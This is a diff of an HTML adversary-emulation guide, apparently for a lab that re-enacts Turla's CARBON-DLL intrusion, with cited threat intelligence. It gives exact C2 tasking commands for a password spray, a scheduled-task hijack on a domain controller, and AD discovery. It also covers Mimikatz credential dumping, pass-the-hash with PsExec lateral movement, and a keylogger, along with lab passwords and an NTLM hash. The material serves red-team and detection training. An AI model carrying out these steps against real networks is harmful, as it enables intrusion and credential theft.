+<p>Open up Microsoft Edge (search for <code translate="no" v-pre>Edge</code> if not in toolbar, <strong>do not use Edge Beta</strong>), decline all first-run start up options, and browse to <code translate="no" v-pre>https://brieftragerin.skt.local/owa</code></p>
 </li>
 </ul>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Wait 1 minute and return to your Kali control server terminal</p>
 <ul>
 <li>Task CARBON-DLL to download and execute the batch script to spray weak
-passwords against the domain admin accounts and attempt to mount the <code v-pre>C$</code> drive of the DC.</li>
+passwords against the domain admin accounts and attempt to mount the <code translate="no" v-pre>C$</code> drive of the DC.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 9b5ef515  '{&quot;id&quot;: 1, &quot;payload&quot;: &quot;password_spray.bat&quot;, &quot;payload_dest&quot;: &quot;C:\\Windows\\Temp\\winsas64.bat&quot;, &quot;cmd&quot;: &quot;C:\\Windows\\Temp\\winsas64.bat&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li><span class="docs-emoji">&#x2757;</span> Verify that the script successfully sprays <code v-pre>Frieda</code>&#x27;s password by checking the task output.
+<li><span class="docs-emoji">&#x2757;</span> Verify that the script successfully sprays <code translate="no" v-pre>Frieda</code>&#x27;s password by checking the task output.
 You should see task output which states the following. It should take approximately 5 minutes to complete:</li>
 </ul>
 <blockquote>
@@ -832,31 +761,30 @@ frieda:Password3! SUCCESS</code></pre>
 </doc-codeblock></div>
 </blockquote>
 </li>
-<li><p>Wait 1 minute and then task CARBON-DLL to remove the password spray script.</p>
-</li>
+<li>Wait 1 minute and then task CARBON-DLL to remove the password spray script.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 9b5ef515  '{&quot;id&quot;: 2, &quot;cmd&quot;: &quot;del /Q C:\\Windows\\Temp\\winsas64.bat&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li>Wait 1 minute and then task CARBON-DLL to download a second version of the CARBON-DLL installer and move it to the <code v-pre>System32</code> folder
+<li>Wait 1 minute and then task CARBON-DLL to download a second version of the CARBON-DLL installer and move it to the <code translate="no" v-pre>System32</code> folder
 on the DC via the mounted drive.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-3" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 9b5ef515 '{&quot;id&quot;: 3, &quot;payload&quot;: &quot;carbon_installer_2.exe&quot;, &quot;payload_dest&quot;: &quot;C:\\Windows\\Temp\\wmimetricsq.exe&quot;, &quot;cmd&quot;: &quot;move C:\\Windows\\Temp\\wmimetricsq.exe \\\\bannik\\C$\\Windows\\System32&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute and then task CARBON-DLL to enumerate remote scheduled tasks on
 the domain controller, using the discovered password for the domain admin
-<code v-pre>Frieda</code></li>
+<code translate="no" v-pre>Frieda</code></li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-4" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 9b5ef515 '{&quot;id&quot;: 4, &quot;cmd&quot;: &quot;schtasks /query /S bannik /U skt\\Frieda /P Password3!&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li><span class="docs-emoji">&#x2757;</span> Verify that the <code v-pre>Consolidator</code> task under the <code v-pre>\Microsoft\Windows\Customer Experience Improvement Program\</code> task folder appears in the output.</li>
+<li><span class="docs-emoji">&#x2757;</span> Verify that the <code translate="no" v-pre>Consolidator</code> task under the <code translate="no" v-pre>\Microsoft\Windows\Customer Experience Improvement Program\</code> task folder appears in the output.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-5" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">grep 'Folder: \\Microsoft\\Windows\\Customer Experience Improvement Program' logs.txt -A 5 -i</code></pre>
 </doc-codeblock></div>
 <ul>
@@ -876,45 +804,44 @@ UsbCeip                                  N/A                    Ready      </cod
 </doc-codeblock></div>
 </blockquote>
 </li>
-<li><p>Wait 1 minute and then task CARBON-DLL to modify a remote scheduled task using the discovered password for the domain
-admin <code v-pre>Frieda</code> (<a href="https://www.cisa.gov/uscert/ncas/analysis-reports/ar20-303a">https://www.cisa.gov/uscert/ncas/analysis-reports/ar20-303a</a>).</p>
-</li>
+<li>Wait 1 minute and then task CARBON-DLL to modify a remote scheduled task using the discovered password for the domain
+admin <code translate="no" v-pre>Frieda</code> (<a href="https://www.cisa.gov/uscert/ncas/analysis-reports/ar20-303a">https://www.cisa.gov/uscert/ncas/analysis-reports/ar20-303a</a>).</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-6" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 9b5ef515 '{&quot;id&quot;: 5, &quot;cmd&quot;: &quot;schtasks /Change /S bannik /U skt\\Frieda /P Password3! /TN \&quot;\\Microsoft\\Windows\\Customer Experience Improvement Program\\Consolidator\&quot; /TR %SystemRoot%\\System32\\wmimetricsq.exe&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute and then task CARBON-DLL to remotely start the modified scheduled task on the domain controller.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-7" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task 9b5ef515 '{&quot;id&quot;: 6, &quot;cmd&quot;: &quot;schtasks /Run /S bannik /U skt\\Frieda /P Password3! /TN \&quot;\\Microsoft\\Windows\\Customer Experience Improvement Program\\Consolidator\&quot; /I&quot;}'</code></pre>
 </doc-codeblock></div>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your control server output and confirm the registration of a new
 CARBON-DLL implant on the domain controller.</p>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your tasking window and task the new CARBON-DLL implant
 with discovery commands to be run on the domain controller.</p>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-8" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task a3e63922 '{&quot;id&quot;: 0, &quot;cmd&quot;: &quot;net group /domain&quot;}'</code></pre>
 </doc-codeblock></div>
-<p><span class="docs-emoji">&#x2757;</span> Verify that the <code v-pre>Web Servers</code> and <code v-pre>Web Server Admins</code> groups are in the output.</p>
+<p><span class="docs-emoji">&#x2757;</span> Verify that the <code translate="no" v-pre>Web Servers</code> and <code translate="no" v-pre>Web Server Admins</code> groups are in the output.</p>
 <ul>
 <li>Wait 1 minute and then task CARBON-DLL to enumerate both groups for their members.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-9" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task a3e63922 '{&quot;id&quot;: 1, &quot;cmd&quot;: &quot;net group \&quot;Web Servers\&quot; /domain &amp;&amp; net group \&quot;Web Server Admins\&quot; /domain&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute and then task CARBON-DLL to enumerate the Active Directory
 Computers.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-10" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task a3e63922 '{&quot;id&quot;: 2, &quot;cmd&quot;: &quot;dsquery * -filter \&quot;(&amp;(objectclass=computer))\&quot; -attr *&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li>Ensure <code v-pre>khabibulin</code> is in the output and confirm the <code v-pre>Description</code> value is
+<li>Ensure <code translate="no" v-pre>khabibulin</code> is in the output and confirm the <code translate="no" v-pre>Description</code> value is
 &quot;Adalwolfa Workstation&quot;.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-4-code-11" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">grep 'cn: khabibulin' logs.txt -C 2 -i</code></pre>
 </doc-codeblock></div>
 <ul>
@@ -935,12 +862,7 @@ distinguishedName: CN=khabibulin,CN=Computers,DC=skt,DC=local</code></pre>
 </blockquote>
 </li>
 </ul>
-<doc-anchor-target id="moyai-source-code-4">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-4">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-4"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li><a href="../../resources/payloads/carbon/password_spray.bat">Password spray batch script</a></li>
 <li><a href="../../../resources/carbon/carboninstaller/">CARBON-DLL installer</a>
@@ -969,12 +891,7 @@ distinguishedName: CN=khabibulin,CN=Computers,DC=skt,DC=local</code></pre>
 </ul>
 </li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-4">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-4">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-4"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li><a href="https://securelist.com/the-epic-turla-operation/65545/">https://securelist.com/the-epic-turla-operation/65545/</a></li>
 <li><a href="https://www.cisa.gov/uscert/ncas/analysis-reports/ar20-303a">https://www.cisa.gov/uscert/ncas/analysis-reports/ar20-303a</a></li>
@@ -983,34 +900,24 @@ distinguishedName: CN=khabibulin,CN=Computers,DC=skt,DC=local</code></pre>
 <li><a href="https://www.gdata.pt/blog/2015/01/23926-analysis-of-project-cobra">https://www.gdata.pt/blog/2015/01/23926-analysis-of-project-cobra</a></li>
 </ul>
 <br>
-<doc-anchor-target id="step-6---preparation-for-lateral-movement-onto-second-host">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#step-6---preparation-for-lateral-movement-onto-second-host">#</doc-anchor-trigger>
-        <span>Step 6 - Preparation for Lateral Movement onto Second Host</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
-<p>Step 6 emulates Turla downloading and executing Mimikatz as <code v-pre>terabox.exe</code>
+<h2 id="step-6---preparation-for-lateral-movement-onto-second-host">Step 6 - Preparation for Lateral Movement onto Second Host</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
+<p>Step 6 emulates Turla downloading and executing Mimikatz as <code translate="no" v-pre>terabox.exe</code>
 after gaining persistance on the machine. Execution of Mimikatz will reveal a
-cached NTLM hash for the admin user <code v-pre>Adalwolfa</code>. This username/hash combination
+cached NTLM hash for the admin user <code translate="no" v-pre>Adalwolfa</code>. This username/hash combination
 will be used in the next step for lateral movement.</p>
 <hr>
-<doc-anchor-target id="-procedures-5">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-5">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="-procedures-5"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
 <ul>
-<li>From your Kali C2 terminal, task the CARBON-DLL implant on the DC to download and execute mimikatz lsadump (note that the file gets downloaded to <code v-pre>C:\Windows\\Temp\</code> and then gets moved to <code v-pre>C:\Windows\System32</code> after download since the CARBON-DLL communications library module cannot download directly to privileged locations):</li>
+<li>From your Kali C2 terminal, task the CARBON-DLL implant on the DC to download and execute mimikatz lsadump (note that the file gets downloaded to <code translate="no" v-pre>C:\Windows\\Temp\</code> and then gets moved to <code translate="no" v-pre>C:\Windows\System32</code> after download since the CARBON-DLL communications library module cannot download directly to privileged locations):</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task a3e63922 '{&quot;id&quot;: 3, &quot;payload&quot;: &quot;mimikatz.exe&quot;, &quot;payload_dest&quot;: &quot;C:\\Windows\\Temp\\terabox.exe&quot;, &quot;cmd&quot;: &quot;move C:\\Windows\\Temp\\terabox.exe C:\\Windows\\System32\\terabox.exe &amp;&amp; C:\\Windows\\System32\\terabox.exe \&quot;lsdu::go /ynot\&quot; \&quot;quit\&quot;&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
-<li><span class="docs-emoji">&#x2757;</span> Verify that the NTLM hash for <code v-pre>adalwolfa</code> is included in the output.</li>
+<li><span class="docs-emoji">&#x2757;</span> Verify that the NTLM hash for <code translate="no" v-pre>adalwolfa</code> is included in the output.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-5-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">grep 'NTLM : 07d128430a6338f8d537f6b3ae1dc136' logs.txt -C 5 -i</code></pre>
 </doc-codeblock></div>
 <ul>
@@ -1035,12 +942,7 @@ Hash NTLM: 07d128430a6338f8d537f6b3ae1dc136
 </blockquote>
 </li>
 </ul>
-<doc-anchor-target id="moyai-source-code-5">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-5">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-5"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li><a href="../../../resources/carbon/orchestrator/">CARBON-DLL Orchestrator</a>
 <ul>
@@ -1056,50 +958,38 @@ Hash NTLM: 07d128430a6338f8d537f6b3ae1dc136
 </li>
 <li><a href="../../../resources/mimikatz/">Mimikatz</a></li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-5">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-5">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-5"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
-<li><a href="https://www.ncsc.admin.ch/ncsc/en/home/dokumentation/berichte/fachberichte/technical-report_apt_case_ruag.html" class="outbound" target="_blank"><span>Report 4: SwissCERT - RUAG Report</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
-<li><a href="https://symantec-enterprise-blogs.security.com/blogs/threat-intelligence/waterbug-espionage-governments" class="outbound" target="_blank"><span>Report 9: Symantec - Waterbug New Toolset</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" role="presentation"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://www.ncsc.admin.ch/ncsc/en/home/dokumentation/berichte/fachberichte/technical-report_apt_case_ruag.html" class="outbound" target="_blank"><span>Report 4: SwissCERT - RUAG Report</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
+<li><a href="https://symantec-enterprise-blogs.security.com/blogs/threat-intelligence/waterbug-espionage-governments" class="outbound" target="_blank"><span>Report 9: Symantec - Waterbug New Toolset</span><svg xmlns="http://www.w3.org/2000/svg" class="retype-outbound-trigger docs-icon ml-1" viewBox="0 0 24 24" aria-hidden="true" focusable="false"><g fill="currentColor"><path d="M15.5 2.25a.75.75 0 0 1 .75-.75h5.5a.75.75 0 0 1 .75.75v5.5a.75.75 0 0 1-1.5 0V4.06l-6.22 6.22a.75.75 0 1 1-1.06-1.06L19.94 3h-3.69a.75.75 0 0 1-.75-.75Z"/><path d="M2.5 4.25c0-.966.784-1.75 1.75-1.75h8.5a.75.75 0 0 1 0 1.5h-8.5a.25.25 0 0 0-.25.25v15.5c0 .138.112.25.25.25h15.5a.25.25 0 0 0 .25-.25v-8.5a.75.75 0 0 1 1.5 0v8.5a1.75 1.75 0 0 1-1.75 1.75H4.25a1.75 1.75 0 0 1-1.75-1.75V4.25Z"/></g></svg></a></li>
 <li><a href="https://www.welivesecurity.com/2017/03/30/carbon-paper-peering-turlas-second-stage-backdoor/">https://www.welivesecurity.com/2017/03/30/carbon-paper-peering-turlas-second-stage-backdoor/</a></li>
 <li><a href="https://www.ncsc.admin.ch/ncsc/en/home/dokumentation/berichte/fachberichte/technical-report_apt_case_ruag.html">https://www.ncsc.admin.ch/ncsc/en/home/dokumentation/berichte/fachberichte/technical-report_apt_case_ruag.html</a></li>
 <li><a href="https://www.gdata.pt/blog/2015/01/23926-analysis-of-project-cobra">https://www.gdata.pt/blog/2015/01/23926-analysis-of-project-cobra</a></li>
 </ul>
 <br>
-<doc-anchor-target id="step-7---lateral-movement-to-second-workstation">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#step-7---lateral-movement-to-second-workstation">#</doc-anchor-trigger>
-        <span>Step 7 - Lateral Movement to Second Workstation</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
+<h2 id="step-7---lateral-movement-to-second-workstation">Step 7 - Lateral Movement to Second Workstation</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
 <p>Step 7 emulates Turla preparing for and performing lateral movement to a second
 workstation in the domain, the Windows workstation belonging to Adalwolfa.</p>
-<p>Adalwolfa logs into their workstation <code v-pre>khabibulin (10.20.20.104)</code> and opens up
+<p>Adalwolfa logs into their workstation <code translate="no" v-pre>khabibulin (10.20.20.104)</code> and opens up
 Edge to prepare for their legitimate user activity.</p>
 <p>In the meantime, the CARBON-DLL implant on the domain controller downloads
 PsExec and a third copy of the CARBON-DLL installer, downloading both initially
-to <code v-pre>C:\Windows\Temp</code> before moving both executables to <code v-pre>C:\Windows\System32\</code>.</p>
+to <code translate="no" v-pre>C:\Windows\Temp</code> before moving both executables to <code translate="no" v-pre>C:\Windows\System32\</code>.</p>
 <p>Next, using the Mimikatz binary previously downloaded to the domain controller
 and Adalwolfa&#x27;s discovered NTLM hash, CARBON-DLL performs pass-the-hash to copy
 the installer to Adalwolfa&#x27;s workstation and PsExec to remotely execute the
 installer to install CARBON-DLL on Adalwolfa&#x27;s workstation.</p>
 <hr>
-<doc-anchor-target id="-procedures-6">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#-procedures-6">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</span>
-    </h3>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code v-pre>bannik (10.20.10.9)</code> as <code v-pre>Frieda</code>.
-Minimize (do not close) the <code v-pre>bannik (10.20.10.9)</code> RDP window.</p>
+<h3 id="-procedures-6"><span class="docs-emoji">&#x2623;&#xFE0F;</span> Procedures</h3>
+<p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Return to your RDP session to <code translate="no" v-pre>bannik (10.20.10.9)</code> as <code translate="no" v-pre>Frieda</code>.
+Minimize (do not close) the <code translate="no" v-pre>bannik (10.20.10.9)</code> RDP window.</p>
 <ul>
-<li>Start a new RDP session to <code v-pre>khabibulin (10.20.20.104)</code> as <code v-pre>adalwolfa</code>:</li>
+<li>Start a new RDP session to <code translate="no" v-pre>khabibulin (10.20.20.104)</code> as <code translate="no" v-pre>adalwolfa</code>:</li>
 </ul>
+<retype-table copy-text="| Username   | Password |
+| :--------: | :---------------: |
+| skt\adalwolfa  | Password2! |">
 <div class="table-wrapper scrollbar overflow-hidden">
 <table class="comfortable">
 <thead>
@@ -1116,24 +1006,27 @@ Minimize (do not close) the <code v-pre>bannik (10.20.10.9)</code> RDP window.</
 </tbody>
 </table>
 </div>
+</retype-table>
 <ul>
-<li><p>Close any spurious windows</p>
+<li>
+<p>Close any spurious windows</p>
 </li>
-<li><p>Open up Edge, but don&#x27;t browse to any website just yet. The browser process is needed for Carbon comms lib DLL injection to occur.</p>
+<li>
+<p>Open up Edge, but don&#x27;t browse to any website just yet. The browser process is needed for Carbon comms lib DLL injection to occur.</p>
 </li>
 </ul>
 <p><span class="docs-emoji">&#x27A1;&#xFE0F;</span> Wait 1 minute and return to your Kali control server terminal</p>
 <ul>
 <li>Task the CARBON-DLL implant on the domain controller to download PsExec.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-6-code-1" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task a3e63922 '{&quot;id&quot;: 4, &quot;payload&quot;: &quot;PsExec.exe&quot;, &quot;payload_dest&quot;: &quot;C:\\Windows\\Temp\\tmp5712.tmp&quot;, &quot;cmd&quot;: &quot;move C:\\Windows\\Temp\\tmp5712.tmp C:\\Windows\\System32\\wsqsp.exe &amp;&amp; dir C:\\Windows\\System32\\wsqsp.exe&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
 <li>Wait 1 minute and then task the CARBON-DLL implant on the domain controller
 to download a third copy of the CARBON-DLL installer.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-6-code-2" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task a3e63922 '{&quot;id&quot;: 5, &quot;payload&quot;: &quot;carbon_installer_3.exe&quot;, &quot;payload_dest&quot;: &quot;C:\\Windows\\Temp\\tmp1283.tmp&quot;, &quot;cmd&quot;: &quot;move C:\\Windows\\Temp\\tmp1283.tmp C:\\Windows\\System32\\wsqmanager.exe &amp;&amp; dir C:\\Windows\\System32\\wsqmanager.exe&quot;}'</code></pre>
 </doc-codeblock></div>
 <ul>
@@ -1141,22 +1034,17 @@ to download a third copy of the CARBON-DLL installer.</li>
 to use the previously downloaded Mimikatz to pass-the-hash and (1) copy the
 installer to Adalwolfa&#x27;s workstation and (2) execute it using PsExec.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-6-code-3" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task a3e63922 '{&quot;id&quot;: 6, &quot;cmd&quot;: &quot;C:\\Windows\\System32\\terabox.exe \&quot;pr::d\&quot; \&quot;slsa::htp /user:adalwolfa /domain:skt /ntlm:07d128430a6338f8d537f6b3ae1dc136 /remotepc:khabibulin /pexe:C:\\Windows\\System32\\wsqsp.exe /sys:1 /prun:C:\\Windows\\System32\\wsqmanager.exe\&quot; \&quot;quit\&quot;&quot;}'</code></pre>
 </doc-codeblock></div>
 <p><span class="docs-emoji">&#x2757;</span> Verify that a new Carbon implant has been registered with the control server.</p>
 <ul>
 <li>Wait 1 minute and then task the CARBON-DLL implant on the domain controller to clean up dropped files.</li>
 </ul>
-<div class="codeblock-wrapper"><doc-codeblock>
+<div id="-procedures-6-code-4" class="codeblock-wrapper"><doc-codeblock>
 <pre translate="no" class="language-bash"><code v-pre class="language-bash">./evalsC2client.py --set-task a3e63922 '{&quot;id&quot;: 7, &quot;cmd&quot;: &quot;del /Q C:\\Windows\\System32\\terabox.exe C:\\Windows\\System32\\wsqsp.exe C:\\Windows\\System32\\wsqmanager.exe&quot;}'</code></pre>
 </doc-codeblock></div>
-<doc-anchor-target id="moyai-source-code-6">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#moyai-source-code-6">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F5FF;</span> Source Code</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="moyai-source-code-6"><span class="docs-emoji">&#x1F5FF;</span> Source Code</h3>
 <ul>
 <li><a href="../../../resources/carbon/carboninstaller/">CARBON-DLL installer</a>
 <ul>
@@ -1185,12 +1073,7 @@ installer to Adalwolfa&#x27;s workstation and (2) execute it using PsExec.</li>
 </li>
 <li><a href="../../../resources/mimikatz/">Mimikatz</a></li>
 </ul>
-<doc-anchor-target id="microscope-cited-intelligence-6">
-    <h3>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#microscope-cited-intelligence-6">#</doc-anchor-trigger>
-        <span><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</span>
-    </h3>
-</doc-anchor-target>
+<h3 id="microscope-cited-intelligence-6"><span class="docs-emoji">&#x1F52C;</span> Cited Intelligence</h3>
 <ul>
 <li><a href="https://www.ncsc.admin.ch/ncsc/en/home/dokumentation/berichte/fachberichte/technical-report_apt_case_ruag.html">https://www.ncsc.admin.ch/ncsc/en/home/dokumentation/berichte/fachberichte/technical-report_apt_case_ruag.html</a></li>
 <li><a href="https://symantec-enterprise-blogs.security.com/blogs/threat-intelligence/waterbug-espionage-governments">https://symantec-enterprise-blogs.security.com/blogs/threat-intelligence/waterbug-espionage-governments</a></li>
@@ -1198,90 +1081,79 @@ installer to Adalwolfa&#x27;s workstation and (2) execute it using PsExec.</li>
 <li><a href="https://www.welivesecurity.com/2017/03/30/carbon-paper-peering-turlas-second-stage-backdoor/">https://www.welivesecurity.com/2017/03/30/carbon-paper-peering-turlas-second-stage-backdoor/</a></li>
 </ul>
 <br>
-<doc-anchor-target id="step-8---credential-access-on-admin-host">
-    <h2>
-        <doc-anchor-trigger class="header-anchor-trigger" to="#step-8---credential-access-on-admin-host">#</doc-anchor-trigger>
-        <span>Step 8 - Credential Access on Admin Host</span>
-    </h2>
-</doc-anchor-target>
-<p><span class="docs-emoji">&#x1F3A4;</span> <code v-pre>Voice Track:</code></p>
-<p>Step 8 emulates Turla dropping a custom keylogger binary (<code v-pre>wingtsvcupdt.exe</code>) on
-<code v-pre>Adalwolfa</code>&#x27;s workstation and harvesting credentials from the system.</p>
+<h2 id="step-8---credential-access-on-admin-host">Step 8 - Credential Access on Admin Host</h2>
+<p><span class="docs-emoji">&#x1F3A4;</span> <code translate="no" v-pre>Voice Track:</code></p>
+<p>Step 8 emulates Turla dropping a custom keylogger binary (<code translate="no" v-pre>wingtsvcupdt.exe</code>) on
+<code translate="no" v-pre>Adalwolfa</code>&#x27;s workstation and harvesting credentials from the system.</p>
 <p>Once the tools have been dropped by the CARBON-DLL, the keylogger is executed
-and begins logging keystrokes to <code v-pre>%temp%\~DFA512.tmp</code> The keylogger is used
-to collect SSH credentials that <code v-pre>Adalwolfa</code> was using on their system while the
+and begins logging keystrokes to <code translate="no" v-pre>%temp%\~DFA512.tmp</code> The keylogger is used
+to collect SSH credentials that <code translate="no" v-pre>Adalwolfa</code> was using on their system while the
 keylogger was running.</p>
